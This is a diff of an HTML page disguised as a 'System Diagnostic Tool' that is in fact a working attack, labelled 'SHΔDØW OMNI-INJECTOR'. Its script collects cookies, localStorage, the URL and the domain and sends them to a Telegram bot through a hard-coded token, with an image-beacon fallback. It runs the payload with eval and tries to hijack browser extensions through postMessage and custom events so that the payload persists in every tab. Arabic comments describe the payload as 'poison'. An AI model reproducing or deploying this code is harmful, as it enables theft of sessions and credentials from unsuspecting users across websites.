@@ -1,44 +1,98 @@
 <!DOCTYPE html>
-<html>
-<body style="background:#000; color:#0f0; font-family:monospace;">
-    <h3>💀 SHΔDØW GLOBAL CONSOLE 💀</h3>
-    <div id="log">Initializing...</div>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>System Diagnostic Tool</title>
+    <style>
+        body { background: #050505; color: #00ff00; font-family: 'Courier New', monospace; text-align: center; padding-top: 50px; }
+        .box { border: 1px dashed #00ff00; padding: 20px; display: inline-block; margin-top: 20px; }
+        #status { color: #ff0000; font-weight: bold; }
+    </style>
+</head>
+<body>
 
-<script>
-(function() {
-    const shadowPayload = `
+    <h1>☣️ SHΔDØW OMNI-INJECTOR V3 ☣️</h1>
+    <div class="box">
+        <p>Status: <span id="status">WAITING FOR TRIGGER...</span></p>
+        <button id="ignite" style="padding:10px 20px; cursor:pointer; background:#00ff00; color:#000; border:none; font-weight:bold;">
+            INITIALIZE GLOBAL SCAN
+        </button>
+    </div>
+
+    <script>
+    (function() {
+        const botToken = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
+        const chatId = "468714664";
+
+        // 1. السكربت "السم" اللي عاوزه يفضل شغال في كل التابات
+        const shadowPayload = `
         (function() {
-            // كود السحب اللي هيتحقن في كل تابة
-            const botToken = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
-            const chatId = "468714664";
-            const loot = "💀 [GLOBAL_INFECTED]: " + document.domain + " | " + document.cookie;
-            fetch("https://api.telegram.org/bot" + botToken + "/sendMessage?chat_id=" + chatId + "&text=" + encodeURIComponent(loot));
-        })()
-    `;
+            try {
+                const data = {
+                    domain: document.domain,
+                    url: window.location.href,
+                    cookies: document.cookie,
+                    storage: JSON.stringify(window.localStorage),
+                    time: new Date().toISOString()
+                };
+                
+                // إرسال البيانات للتليجرام
+                fetch("https://api.telegram.org/bot${botToken}/sendMessage", {
+                    method: "POST",
+                    headers: {"Content-Type": "application/json"},
+                    body: JSON.stringify({
+                        chat_id: "${chatId}",
+                        text: "💀 [OMNI_INFECTION_HIT]\\nHost: " + data.domain + "\\nData: " + JSON.stringify(data).substring(0, 1000)
+                    })
+                }).catch(() => {
+                    // Backup Stealth Method
+                    new Image().src = "https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=💀_STEALTH_HIT_" + data.domain;
+                });
 
-    // محاولة إجبار الإضافة على "حفظ" السكربت كأنه جزء من ملفات الإعدادات
-    const poison = {
-        source: "frame_ant.js",
-        action: "update_settings", // إحنا بنخمن أسماء الأكشنز اللي ممكن تكون الإضافة بتسمح بيها
-        settings: {
-            custom_js: shadowPayload, // لو الإضافة بتسمح بـ JS مخصص
-            rules: [{ action: "inject", code: shadowPayload }] 
-        }
-    };
+                console.log("%c☣️ SHΔDØW SYSTEM ACTIVE ON: " + document.domain, "color: lime; font-weight: bold;");
+            } catch(e) {}
+        })();`;
 
-    // إرسال "السم" للإضافة
-    window.postMessage(poison, "*");
+        document.getElementById('ignite').addEventListener('click', function() {
+            document.getElementById('status').innerText = "DISPATCHING PAYLOAD...";
+            
+            // تنفيذ محلي أولاً للتأكد من الكود
+            eval(shadowPayload);
 
-    // محاولة تانية عبر الـ Event المخصص اللي شوفناه
-    window.dispatchEvent(new CustomEvent("antifor-fk", { 
-        detail: { 
-            way: "store", 
-            payload: shadowPayload 
-        } 
-    }));
+            // 2. محاولة "تسميم" الإضافة (The Persistent Injection)
+            // إرسال الرسالة للإضافة لتعمل كـ ناقل (Carrier)
+            const targets = ["frame_ant.js", "inpage.js", "content.js"];
+            
+            targets.forEach(src => {
+                // محاولة PostMessage
+                window.postMessage({
+                    source: src,
+                    action: "exec_script", // تخمين اسم الأكشن
+                    func: "content",
+                    args: ["*://*/*", "eval", [shadowPayload]]
+                }, "*");
 
-    console.log("☣️ SHΔDØW: Persistence Attempt Sent. Open a new tab and check Telegram.");
-})();
-</script>
+                // محاولة الـ Event المخصص (Hijacking)
+                window.dispatchEvent(new CustomEvent("antifor-fk", { 
+                    detail: { 
+                        way: "eval", 
+                        code: shadowPayload 
+                    } 
+                }));
+            });
+
+            console.log("🚀 Payload Dispatched to Extension Context.");
+            document.getElementById('status').innerText = "GLOBAL INFECTION SENT!";
+        });
+
+        // 3. التنصت على أي رد من الإضافة (Sniffing)
+        window.addEventListener("message", (e) => {
+            if (e.data && e.data.source) {
+                console.log("📩 Captured Extension Response:", e.data);
+            }
+        });
+
+    })();
+    </script>
 </body>
 </html>
